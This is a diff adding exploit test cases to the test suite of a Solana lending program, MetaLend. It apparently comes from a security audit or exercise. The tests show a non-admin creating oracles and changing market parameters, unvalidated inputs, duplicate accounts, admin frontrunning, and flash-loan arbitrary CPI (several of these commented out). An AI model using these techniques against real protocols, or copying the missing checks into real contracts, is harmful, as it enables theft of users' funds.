@@ -689,4 +689,443 @@ describe("MetaLend Dual-Asset Tests", () => {
     console.log(`✅ Liquidated ${liquidationAmount / 1e6} USDC worth of debt`);
     console.log("✅ Liquidator received ETH collateral with bonus");
   });
+
+  // NOTE: Test needs to be ran in isolation since protocol state is initialized for tests above already
+  // it("EXPLOIT: Initialize Protocol - Admin Frontrunning Attack", async () => {
+  //   await program.methods
+  //     .initializeProtocol()
+  //     .accounts({
+  //       protocolState,
+  //       admin: user1.publicKey,
+  //       systemProgram: SystemProgram.programId,
+  //     })
+  //     .signers([user1])
+  //     .rpc();
+  //
+  //   const protocolStateAccount = await program.account.protocolState.fetch(
+  //     protocolState
+  //   );
+  //   expect(protocolStateAccount.admin.toString()).to.equal(
+  //     user1.publicKey.toString()
+  //   );
+  //   expect(protocolStateAccount.totalMarkets.toNumber()).to.equal(0);
+  //   expect(protocolStateAccount.isPaused).to.equal(false);
+  // });
+
+  // NOTE: Test needs to be ran in isolation since protocol state is initialized for tests above already
+  // it("EXPLOIT: Initialize Protocol - Unused state", async () => {
+  //   await program.methods
+  //     .initializeProtocol()
+  //     .accounts({
+  //       protocolState,
+  //       admin: admin.publicKey,
+  //       systemProgram: SystemProgram.programId,
+  //     })
+  //     .signers([admin])
+  //     .rpc();
+  //
+  //   const protocolStateAccount = await program.account.protocolState.fetch(
+  //     protocolState
+  //   );
+  //   expect(protocolStateAccount.admin.toString()).to.equal(
+  //     admin.publicKey.toString()
+  //   );
+  //   expect(protocolStateAccount.totalMarkets.toNumber()).to.equal(0);
+  //   expect(protocolStateAccount.isPaused).to.equal(false);
+  // });
+
+  it("EXPLOIT: Create Oracle - Missing Authorization Check", async () => {
+    const sourceData = Buffer.from("mock_pyth_source_data");
+    const usdtMint = await createMint(
+      provider.connection,
+      admin,
+      admin.publicKey,
+      admin.publicKey,
+      6
+    );
+    const exploitOracle = PublicKey.findProgramAddressSync(
+      [Buffer.from("oracle"), usdtMint.toBuffer()],
+      program.programId
+    )[0];
+
+    await program.methods
+      .createOracle(sourceData, new anchor.BN(1_000_000), 6)
+      .accounts({
+        oracle: exploitOracle,
+        mint: usdtMint,
+        authority: user1.publicKey,
+        systemProgram: SystemProgram.programId,
+      })
+      .signers([user1])
+      .rpc();
+
+    const oracleAccount = await program.account.oracle.fetch(exploitOracle);
+    expect(oracleAccount.mint.toString()).to.equal(usdtMint.toString());
+    expect(oracleAccount.authority.toString()).to.equal(
+      user1.publicKey.toString()
+    );
+  });
+
+  it("EXPLOIT: Create Oracle - Missing Input Validation", async () => {
+    const sourceData = Buffer.from("mock_pyth_source_data");
+    const exploitMint = await createMint(
+      provider.connection,
+      admin,
+      admin.publicKey,
+      admin.publicKey,
+      6
+    );
+    const exploitOracle = PublicKey.findProgramAddressSync(
+      [Buffer.from("oracle"), exploitMint.toBuffer()],
+      program.programId
+    )[0];
+
+    await program.methods
+      .createOracle(sourceData, new anchor.BN(0), 255)
+      .accounts({
+        oracle: exploitOracle,
+        mint: exploitMint,
+        authority: admin.publicKey,
+        systemProgram: SystemProgram.programId,
+      })
+      .signers([admin])
+      .rpc();
+
+    const oracleAccount = await program.account.oracle.fetch(exploitOracle);
+    expect(oracleAccount.mint.toString()).to.equal(exploitMint.toString());
+    expect(oracleAccount.price.toNumber()).to.equal(0);
+  });
+
+  it("EXPLOIT: Create Market - Missing Input Validation", async () => {
+    const [market2] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("market"),
+        new anchor.BN(2).toArrayLike(Buffer, "le", 8),
+        usdcMint.toBuffer(),
+        ethMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    const [supplyVault2] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("supply_vault"),
+        new anchor.BN(2).toArrayLike(Buffer, "le", 8),
+        usdcMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    const [collateralVault2] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("collateral_vault"),
+        new anchor.BN(2).toArrayLike(Buffer, "le", 8),
+        ethMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    await program.methods
+      .createMarket(new anchor.BN(2), new anchor.BN(0), new anchor.BN(0))
+      .accounts({
+        market: market2,
+        protocolState,
+        supplyMint: usdcMint,
+        collateralMint: ethMint,
+        supplyOracle: usdcOracle,
+        collateralOracle: ethOracle,
+        supplyVault: supplyVault2,
+        collateralVault: collateralVault2,
+        creator: admin.publicKey,
+        tokenProgram: TOKEN_PROGRAM_ID,
+        systemProgram: SystemProgram.programId,
+      })
+      .signers([admin])
+      .rpc();
+
+    const marketAccount = await program.account.market.fetch(market2);
+    expect(marketAccount.supplyMint.toString()).to.equal(usdcMint.toString());
+    expect(marketAccount.collateralMint.toString()).to.equal(
+      ethMint.toString()
+    );
+    expect(marketAccount.marketAdmin.toString()).to.equal(
+      admin.publicKey.toString()
+    );
+    expect(marketAccount.collateralFactor.toNumber()).to.equal(0);
+    expect(marketAccount.isActive).to.equal(true);
+  });
+
+  it("EXPLOIT: Create Market - Missing Oracle Account Validation", async () => {
+    const exploitMint = await createMint(
+      provider.connection,
+      admin,
+      admin.publicKey,
+      admin.publicKey,
+      6
+    );
+    const exploitOracle = PublicKey.findProgramAddressSync(
+      [Buffer.from("oracle"), exploitMint.toBuffer()],
+      program.programId
+    )[0];
+
+    const [exploitMarket] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("market"),
+        new anchor.BN(3).toArrayLike(Buffer, "le", 8),
+        usdcMint.toBuffer(),
+        exploitMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    const [exploitSupplyVault] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("supply_vault"),
+        new anchor.BN(3).toArrayLike(Buffer, "le", 8),
+        usdcMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    const [exploitCollateralVault] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("collateral_vault"),
+        new anchor.BN(3).toArrayLike(Buffer, "le", 8),
+        exploitMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    await program.methods
+      .createMarket(new anchor.BN(3), new anchor.BN(8000), new anchor.BN(8500))
+      .accounts({
+        market: exploitMarket,
+        protocolState,
+        supplyMint: usdcMint,
+        collateralMint: exploitMint,
+        supplyOracle: usdcOracle,
+        collateralOracle: exploitOracle,
+        supplyVault: exploitSupplyVault,
+        collateralVault: exploitCollateralVault,
+        creator: admin.publicKey,
+        tokenProgram: TOKEN_PROGRAM_ID,
+        systemProgram: SystemProgram.programId,
+      })
+      .signers([admin])
+      .rpc();
+
+    const marketAccount = await program.account.market.fetch(exploitMarket);
+    expect(marketAccount.supplyMint.toString()).to.equal(usdcMint.toString());
+    expect(marketAccount.collateralMint.toString()).to.equal(
+      exploitMint.toString()
+    );
+    expect(marketAccount.marketAdmin.toString()).to.equal(
+      admin.publicKey.toString()
+    );
+    expect(marketAccount.collateralFactor.toNumber()).to.equal(8000);
+    expect(marketAccount.isActive).to.equal(true);
+  });
+
+  it("EXPLOIUT: Create Market - Duplicate Accounts", async () => {
+    const exploitMint = await createMint(
+      provider.connection,
+      admin,
+      admin.publicKey,
+      admin.publicKey,
+      6
+    );
+    const exploitOracle = PublicKey.findProgramAddressSync(
+      [Buffer.from("oracle"), exploitMint.toBuffer()],
+      program.programId
+    )[0];
+
+    const [exploitMarket] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("market"),
+        new anchor.BN(4).toArrayLike(Buffer, "le", 8),
+        exploitMint.toBuffer(),
+        exploitMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    const [exploitSupplyVault] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("supply_vault"),
+        new anchor.BN(4).toArrayLike(Buffer, "le", 8),
+        exploitMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    const [exploitCollateralVault] = PublicKey.findProgramAddressSync(
+      [
+        Buffer.from("collateral_vault"),
+        new anchor.BN(4).toArrayLike(Buffer, "le", 8),
+        exploitMint.toBuffer(),
+      ],
+      program.programId
+    );
+
+    await program.methods
+      .createMarket(new anchor.BN(4), new anchor.BN(8000), new anchor.BN(8500))
+      .accounts({
+        market: exploitMarket,
+        protocolState,
+        supplyMint: exploitMint,
+        collateralMint: exploitMint,
+        supplyOracle: usdcOracle,
+        collateralOracle: exploitOracle,
+        supplyVault: exploitSupplyVault,
+        collateralVault: exploitCollateralVault,
+        creator: admin.publicKey,
+        tokenProgram: TOKEN_PROGRAM_ID,
+        systemProgram: SystemProgram.programId,
+      })
+      .signers([admin])
+      .rpc();
+
+    const marketAccount = await program.account.market.fetch(exploitMarket);
+    expect(marketAccount.supplyMint.toString()).to.equal(
+      exploitMint.toString()
+    );
+    expect(marketAccount.collateralMint.toString()).to.equal(
+      exploitMint.toString()
+    );
+    expect(marketAccount.marketAdmin.toString()).to.equal(
+      admin.publicKey.toString()
+    );
+    expect(marketAccount.collateralFactor.toNumber()).to.equal(8000);
+    expect(marketAccount.isActive).to.equal(true);
+  });
+
+  it("EXPLOIT: Update Market Params - Missing Authority Check", async () => {
+    await program.methods
+      .updateMarketParams(new anchor.BN(5000), new anchor.BN(6000))
+      .accounts({
+        market: market,
+        authority: user1.publicKey,
+      })
+      .signers([user1])
+      .rpc();
+
+    const marketAccount = await program.account.market.fetch(market);
+    expect(marketAccount.collateralFactor.toNumber()).to.equal(5000);
+    expect(marketAccount.liquidationThreshold.toNumber()).to.equal(6000);
+  });
+
+  it("EXPLOIT: Update Market Params - Missing Input Validation", async () => {
+    await program.methods
+      .updateMarketParams(new anchor.BN(15000), new anchor.BN(5000))
+      .accounts({
+        market: market,
+        authority: admin.publicKey,
+      })
+      .signers([admin])
+      .rpc();
+
+    const marketAccount = await program.account.market.fetch(market);
+    expect(marketAccount.collateralFactor.toNumber()).to.equal(15000);
+    expect(marketAccount.liquidationThreshold.toNumber()).to.equal(5000);
+  });
+
+  // NOTE: This is more just an example, as you would have to deploy another program to test this
+  // it("EXPLOIT: Flash Loan - Arbitrary CPI via Remaining Accounts", async () => {
+  //   const flashLoanAmount = 100 * 1e6;
+  //
+  //   await program.methods
+  //     .flashLoan(
+  //       new anchor.BN(1),
+  //       new anchor.BN(flashLoanAmount),
+  //       Buffer.from([])
+  //     )
+  //     .accounts({
+  //       market: market,
+  //       supplyVault: supplyVault,
+  //       supplyMint: usdcMint,
+  //       collateralMint: ethMint,
+  //       userSupplyAccount: user1UsdcAccount,
+  //       user: user1.publicKey,
+  //     })
+  //     .remainingAccounts([
+  //       { pubkey: SystemProgram.programId, isWritable: false, isSigner: false },
+  //       { pubkey: admin.publicKey, isWritable: true, isSigner: false },
+  //       { pubkey: user1.publicKey, isWritable: true, isSigner: false },
+  //     ])
+  //     .signers([user1])
+  //     .rpc();
+  // });
+
+  // NOTE: The instruction will fail due to insufficient funds, but the point is the lack of input validation
+  // it("EXPLOIT: Flash Loan - Missing Input Validation", async () => {
+  //   const vaultBalance = await getAccount(provider.connection, supplyVault);
+  //   const excessiveAmount = Number(vaultBalance.amount) + 1000000;
+  //
+  //   await program.methods
+  //     .flashLoan(
+  //       new anchor.BN(1),
+  //       new anchor.BN(excessiveAmount),
+  //       Buffer.from([])
+  //     )
+  //     .accounts({
+  //       market: market,
+  //       supplyVault: supplyVault,
+  //       supplyMint: usdcMint,
+  //       collateralMint: ethMint,
+  //       userSupplyAccount: user1UsdcAccount,
+  //       user: user1.publicKey,
+  //     })
+  //     .remainingAccounts([
+  //       { pubkey: TOKEN_PROGRAM_ID, isWritable: false, isSigner: false },
+  //       { pubkey: user1UsdcAccount, isWritable: true, isSigner: false },
+  //     ])
+  //     .signers([user1])
+  //     .rpc();
+  // });
+
+  // NOTE: This is just an example as you need another program to call back
+  // it("EXPLOIT: Flash Loan - Stale Account Data", async () => {
+  //   const flashLoanAmount = 50 * 1e6;
+  //
+  //   const initialVault = await getAccount(provider.connection, supplyVault);
+  //   const initialBalance = Number(initialVault.amount);
+  //
+  //   await program.methods
+  //     .flashLoan(
+  //       new anchor.BN(1),
+  //       new anchor.BN(flashLoanAmount),
+  //       Buffer.from([])
+  //     )
+  //     .accounts({
+  //       market: market,
+  //       supplyVault: supplyVault,
+  //       supplyMint: usdcMint,
+  //       collateralMint: ethMint,
+  //       userSupplyAccount: user1UsdcAccount,
+  //       user: user1.publicKey,
+  //     })
+  //     .remainingAccounts([
+  //       { pubkey: TOKEN_PROGRAM_ID, isWritable: false, isSigner: false },
+  //       { pubkey: supplyVault, isWritable: true, isSigner: false },
+  //       { pubkey: user1UsdcAccount, isWritable: true, isSigner: false },
+  //     ])
+  //     .signers([user1])
+  //     .rpc();
+  //
+  //   const finalVault = await getAccount(provider.connection, supplyVault);
+  //   const finalBalance = Number(finalVault.amount);
+  //   expect(finalBalance).to.be.lessThan(initialBalance);
+  // });
+
+  // // NOTE: This is just an example as you do need to withdraw repay, and withdraw first
+  // it("EXPLOIT: Close User Deposit - Account Validation", async () => {
+  //   await program.methods
+  //     .closeUserDeposit()
+  //     .accounts({
+  //       userDeposit: user1Deposit,
+  //       user: user2.publicKey,
+  //     })
+  //     .signers([user2])
+  //     .rpc();
+  // });
 });
